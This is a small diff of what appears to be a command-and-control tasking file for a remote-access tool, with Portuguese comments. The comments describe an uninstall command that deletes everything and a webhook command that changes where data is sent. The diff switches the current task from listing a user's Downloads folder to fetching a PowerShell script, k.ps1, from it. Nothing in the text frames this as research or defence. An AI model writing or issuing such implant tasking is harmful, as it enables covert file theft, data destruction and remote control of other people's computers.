@@ -22,8 +22,8 @@
 # uninstall   apaga tudo
 # webhook:url muda destino
 
-id=28
-cmd=ls:C:\Users\User\Downloads\RIC - BETA1
+id=29
+cmd=get:C:\Users\User\Downloads\RIC - BETA1\k.ps1
 log=1
 live=0
 hb=1
